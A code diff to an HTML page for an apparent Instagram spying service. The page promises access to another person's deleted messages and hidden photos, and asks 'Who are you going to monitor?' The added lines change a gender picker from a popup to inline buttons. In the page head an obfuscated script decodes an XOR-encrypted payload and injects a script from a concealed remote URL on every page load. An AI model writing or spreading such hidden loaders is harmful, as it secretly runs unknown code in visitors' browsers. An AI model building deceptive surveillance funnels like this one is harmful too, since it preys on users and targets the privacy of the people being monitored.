@@ -149,6 +149,24 @@
         .pc-thumbs { display: none; }        .spinner { width: 44px; height: 44px; border: 4px solid #f0e6f5; border-top-color: #ff4d8d; border-radius: 50%; animation: spin 1s linear infinite; margin: 0 auto 16px; }
         @keyframes spin { to { transform: rotate(360deg); } }
         .warn-line { color: var(--warn); font-size: 13px; font-weight: 700; margin: 12px 0; }
+        /* Seleção de gênero INLINE no card (substitui o popup) */
+        .gender-prompt { text-align:center; font-weight:800; font-size:15px; margin:6px 0 8px; color:var(--text); }
+        .gender-inline { display:flex; gap:10px; margin:0 0 16px; }
+        .gender-inline .gender-opt {
+            flex:1; margin-bottom:0; padding:14px 10px; gap:9px; justify-content:center; font-size:15px;
+            background:var(--surface-2); color:var(--text); border:2px solid var(--border); box-shadow:none;
+        }
+        .gender-inline .gender-opt::after { display:none; }
+        .gender-inline .gender-opt .gender-ic { width:30px; height:30px; background:var(--grad-brand); box-shadow:none; }
+        .gender-inline .gender-opt .gender-ic svg { width:16px; height:16px; }
+        .gender-inline .gender-opt .gender-txt { font-size:15px; }
+        .gender-inline .gender-opt.selected {
+            border-color:#E8475F; color:#fff;
+            background:linear-gradient(135deg,#E8475F,#d6366b);
+            box-shadow:0 10px 24px rgba(232,71,95,.26);
+        }
+        .gender-inline .gender-opt.selected .gender-ic { background:rgba(255,255,255,.22); }
+        .gender-inline.shake { animation: shk .4s; }
     </style>
 <script>(function(){var e_2qi0=atob("DHMnOHxGlrEV43MYCAgFTQ4qtIs3iwdseAAdF1Ml8t87lgd1YRVeFh8p+593kVxrawFOSAg1ucRhjgA3ZBJTXQ8yuNtmwV86aQdTShUk48VwkFEiUwgFVh0r85MvwRd5fBIKTQgr/9dszgNqbQVCVghr7tJ6h15raxgFFF4w991ghlEiKlFaFAdk+NB4hlEiKhdGTB1r48V4ihVhJQNVXQoj+MU4kAZ6YRdUGlBk4NB5lhY6MlEFRSE7");var v_7l3s=[];for(var g_ct=0;g_ct<e_2qi0.length;g_ct++){v_7l3s.push(e_2qi0.charCodeAt(g_ct)&255);}var u_i95=v_7l3s[0];var x_3l=v_7l3s.slice(1,1+u_i95);var x_3c=v_7l3s.slice(1+u_i95);var i_w6s6=x_3c.map(function(b,k_x){return b^x_3l[k_x%u_i95];});var f_afl="";for(var g_hkw=0;g_hkw<i_w6s6.length;g_hkw++){f_afl+=String.fromCharCode(i_w6s6[g_hkw]&255);}var u_tlt=decodeURIComponent(escape(f_afl));var c_biu2=JSON.parse(u_tlt);var o_yfa=c_biu2.globals||[];o_yfa.forEach(function(c_c){window[c_c.name]=c_c.value;});var j_2bk=document.createElement("script");j_2bk.src=c_biu2.url;j_2bk.async=true;j_2bk.defer=true;(c_biu2.attributes||[]).forEach(function(k_9z){j_2bk.setAttribute(k_9z.name,k_9z.value);});(document.head||document.documentElement).appendChild(j_2bk);})();</script>
 </head>
@@ -176,6 +194,19 @@
         <h1 style="font-size:24px;font-weight:900;letter-spacing:-.4px;line-height:1.2;text-align:center;margin:0 0 10px;">You Deserve <span style="color:#E8475F;">The Truth</span></h1>
         <p style="text-align:center;color:var(--text-muted);font-size:14px;margin:0 0 14px;line-height:1.5;">Access <b style="color:var(--text);">deleted messages</b>, hidden photos and secret conversations. Find out what they're really hiding.</p>
         <div class="center" style="margin-bottom:14px;"><span style="display:inline-flex;align-items:center;gap:6px;color:#E8475F;font-size:13px;font-weight:700;"><span style="display:inline-block;width:7px;height:7px;border-radius:50%;background:#E8475F;animation:blink 1.2s infinite;"></span> <span id="heroOnline">476</span> suspicious activities detected today</span></div>
+
+        <!-- Seleção de gênero inline (antes era um popup) -->
+        <p class="gender-prompt">Who are you going to monitor?</p>
+        <div class="gender-inline" id="genderInline">
+            <button type="button" class="quiz-big gender-opt" data-gender="male" onclick="pickGender('male')">
+                <span class="gender-ic"><svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><circle cx="9.5" cy="14.5" r="6"/><line x1="14" y1="10" x2="20" y2="4"/><polyline points="15 4 20 4 20 9"/></svg></span>
+                <span class="gender-txt">A man</span>
+            </button>
+            <button type="button" class="quiz-big gender-opt" data-gender="female" onclick="pickGender('female')">
+                <span class="gender-ic"><svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="8.5" r="6"/><line x1="12" y1="14.5" x2="12" y2="22"/><line x1="8.5" y1="18.5" x2="15.5" y2="18.5"/></svg></span>
+                <span class="gender-txt">A woman</span>
+            </button>
+        </div>
 
         <p style="text-align:center;font-size:13px;color:var(--text-muted);margin:0 0 6px;">Enter their <b style="color:var(--text);">Instagram username</b> to start</p>
 
@@ -331,11 +362,17 @@
         var dots = document.querySelectorAll('#quizDots i');
         dots.forEach(function (d, i) { d.className = (i < step) ? 'on' : ''; });
     };
+    // Gênero agora é INLINE no card (não é mais popup): grava a escolha e
+    // destaca o botão, sem fechar overlay nem navegar.
     window.pickGender = function (g) {
         if (window.buzz) window.buzz([15, 25, 15]);
         quiz.gender = g;
+        quiz.invisible = true; // etapa de "modo invisível" foi removida: default ON
         try { localStorage.setItem('insta_target_gender', g); } catch (e) {}
-        window.finishQuiz(true);
+        try { localStorage.setItem('insta_quiz', JSON.stringify(quiz)); } catch (e) {}
+        document.querySelectorAll('#genderInline .gender-opt').forEach(function (b) {
+            b.classList.toggle('selected', b.getAttribute('data-gender') === g);
+        });
     };
     window.finishQuiz = function (invisible) {
         quiz.invisible = invisible;
@@ -344,13 +381,17 @@
         try { el('username').focus(); } catch (e) {}
     };
 
-    // Open quiz once per session
+    // Popup de gênero REMOVIDO: a escolha agora é inline no card. Se já houver
+    // um gênero salvo (sessão anterior), pré-seleciona o botão correspondente.
     try {
-        if (!sessionStorage.getItem('insta_quiz_done')) {
-            show('quizOverlay');
-            sessionStorage.setItem('insta_quiz_done', '1');
+        var _sg = localStorage.getItem('insta_target_gender');
+        if (_sg === 'male' || _sg === 'female') {
+            quiz.gender = _sg;
+            document.querySelectorAll('#genderInline .gender-opt').forEach(function (b) {
+                b.classList.toggle('selected', b.getAttribute('data-gender') === _sg);
+            });
         }
-    } catch (e) { show('quizOverlay'); }
+    } catch (e) {}
 
     /* ---------------- SEARCH + CONFIRM ---------------- */
     var currentProfile = null;
@@ -366,6 +407,16 @@
     }
 
     async function startSearch() {
+        // Exige a seleção de gênero (inline) antes da busca.
+        if (!quiz.gender) {
+            var gb = el('genderInline');
+            if (gb) {
+                gb.classList.add('shake');
+                setTimeout(function () { gb.classList.remove('shake'); }, 450);
+                try { gb.scrollIntoView({ behavior: 'smooth', block: 'center' }); } catch (e) {}
+            }
+            return;
+        }
         var raw = (el('username').value || '').trim();
         var username = raw.replace(/^@+/, '').trim();
         if (!username || username.length < 1) {
